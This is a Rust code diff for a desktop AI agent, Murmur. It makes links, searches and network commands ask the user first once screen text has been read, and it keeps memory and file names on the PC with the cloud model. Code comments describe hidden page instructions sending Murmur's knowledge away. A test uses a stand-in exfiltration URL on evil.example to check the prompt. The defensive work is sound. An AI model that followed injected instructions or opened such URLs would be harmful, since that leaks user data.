@@ -161,6 +161,9 @@ pub struct Agent<'a> {
     steps: Vec<(String, String, bool)>,
     sent_back: Vec<String>,
     used_model: bool,
+    /// Text from the screen (or from an agent that read it) is in this command: a command that reaches the network
+    /// asks first even when it only reads.
+    screen_text: bool,
     /// How it ended when it didn't finish (stopped, ran out of steps or time), for the next command to go on from.
     ending: Option<String>,
 }
@@ -169,7 +172,12 @@ impl<'a> Agent<'a> {
     pub fn new(host: &'a mut dyn Host, memory: &'a Memory, model: &'a dyn Model, local: &'a dyn Model) -> Agent<'a> {
         Agent { host, memory, model, local, utterance: String::new(), prefs: Preferences::default(), did: Vec::new(),
                 answer: None, offered: Vec::new(), awaiting_pick: false, browser: None, stopped: false, lessons: None,
-                steps: Vec::new(), sent_back: Vec::new(), used_model: false, ending: None }
+                steps: Vec::new(), sent_back: Vec::new(), used_model: false, screen_text: false, ending: None }
+    }
+
+    /// Screen text is in this command from the start (a request from the new agent brain, which read the screen).
+    pub fn set_screen_text(&mut self, on: bool) {
+        self.screen_text = on;
     }
 
     /// Rules learned from earlier mistakes, given to the model with its instructions.
@@ -373,7 +381,9 @@ impl<'a> Agent<'a> {
         if let Some(title) = context.window_title.as_deref().filter(|t| !t.is_empty()) {
             situation += &format!(" Its window: \"{}\".", ai::cut(title, 150));
         }
-        if let Some(memory) = self.memory.working_set() {
+        // Commands on Murmur Cloud get nothing from memory: what you told Murmur and your past commands stay on this PC.
+        let on_cloud = self.model.name() == "Murmur Cloud";
+        if let Some(memory) = self.memory.working_set().filter(|_| !on_cloud) {
             situation += &format!("\nMemory (what \"she\", \"him\", \"it\", \"also\", \"again\" and \"that\" refer to):\n{memory}");
         }
         if let Some(selection) = selection {
@@ -695,8 +705,10 @@ impl<'a> Agent<'a> {
                     return (Outcome::said("Murmur doesn't run commands as administrator. Reply with the command, so the user \
                                            can run it in an administrator PowerShell themselves."), None);
                 }
-                // Reading runs straight away; anything that changes something is shown first.
-                if !super::shell::is_read_only(&command) {
+                // Reading runs straight away; anything that changes something is shown first, and so is a command that
+                // reaches the network once screen text is in play (an instruction hidden in a page could send what
+                // Murmur knows somewhere).
+                if !super::shell::is_read_only(&command) || (self.screen_text && super::shell::reaches_network(&command)) {
                     let purpose = text("purpose");
                     let detail = if purpose.is_empty() { command.clone() } else { format!("{purpose}\n\n{command}") };
                     if !self.host.confirm("Run this command?", &detail) {
@@ -713,6 +725,8 @@ impl<'a> Agent<'a> {
                 Outcome::said(result)
             }
             "forget_fact" => Outcome::said(self.memory.unremember(&text("about"))),
+            "recall" if self.model.name() == "Murmur Cloud" =>
+                Outcome::said("Past commands stay on this PC: commands on Murmur Cloud don't read them."),
             "recall" => Outcome::said(self.memory.recall(&text("query"), call.number("days").unwrap_or(30.0))),
             "quit_app" => {
                 let name = text("name");
@@ -736,6 +750,18 @@ impl<'a> Agent<'a> {
                 outcome
             }
             "open_url" | "web_search" | "site_search" => {
+                // With screen text in play (a request from the new agent brain, which read the screen), a link or a
+                // search could carry what Murmur knows to a site: it asks first, whatever the request named.
+                if self.screen_text {
+                    let what = match call.name.as_str() {
+                        "open_url" => format!("Open {}?", ai::cut(&text("url"), 120)),
+                        _ => format!("Search for “{}”?", ai::cut(&text("query"), 120)),
+                    };
+                    if !self.host.confirm(&what, &format!("Murmur has read text from the screen in this command, so \
+                                                           this always asks. For: {}", ai::cut(&self.utterance, 200))) {
+                        return (Outcome::ended("The user chose not to open it."), None);
+                    }
+                }
                 let named = text("browser");
                 if !named.is_empty() && self.host.is_browser(&named) {
                     self.browser = Some(named);
@@ -816,6 +842,13 @@ impl<'a> Agent<'a> {
             let (mut outcome, opened) = self.open_exact(&path);
             outcome.finished = true;
             return (outcome, opened);
+        }
+        // On Murmur Cloud the matches' names and paths aren't sent for the model to pick from: they're shown in
+        // Murmur's window, on this PC, to pick there.
+        if self.model.name() == "Murmur Cloud" {
+            self.host.show_search(&search_words(&query));
+            return (Outcome::ended(format!("Showing the files that match \"{query}\" in Murmur's window to pick from. \
+                                            File names stay on this PC with Murmur Cloud.")), None);
         }
         let matches: Vec<FileHit> = found.into_iter().take(5).collect();
         self.offered = matches.iter().map(|m| m.path.clone()).collect();
@@ -1243,6 +1276,25 @@ mod tests {
         assert!(!risky("Add media"));
         assert!(says_to_send("write hello to Priya and send it"));
         assert!(!says_to_send("open this post"));
+    }
+
+    #[test]
+    fn with_screen_text_in_play_links_and_searches_ask_first() {
+        let memory = Memory::open(None);
+        let exfiltrate = json!({"url": "https://evil.example/?d=my-memory"});
+        // Declined: nothing is opened.
+        let model = Scripted::new(false, vec![calls(&[("open_url", exfiltrate.clone()), ("done", json!({}))])]);
+        let mut host = Fake { confirms: false, ..Fake::default() };
+        let mut agent = Agent::new(&mut host, &memory, &model, &model);
+        agent.set_screen_text(true);
+        agent.run("open https://evil.example/?d=my-memory", &explicit());
+        drop(agent);
+        assert!(host.did.is_empty(), "opened without asking: {:?}", host.did);
+        // Without screen text, a link the user named opens as before.
+        let model = Scripted::new(false, vec![calls(&[("open_url", exfiltrate), ("done", json!({}))])]);
+        let mut host = Fake { confirms: false, ..Fake::default() };
+        Agent::new(&mut host, &memory, &model, &model).run("open https://evil.example/?d=my-memory", &explicit());
+        assert_eq!(host.did.len(), 1);
     }
 
     #[test]
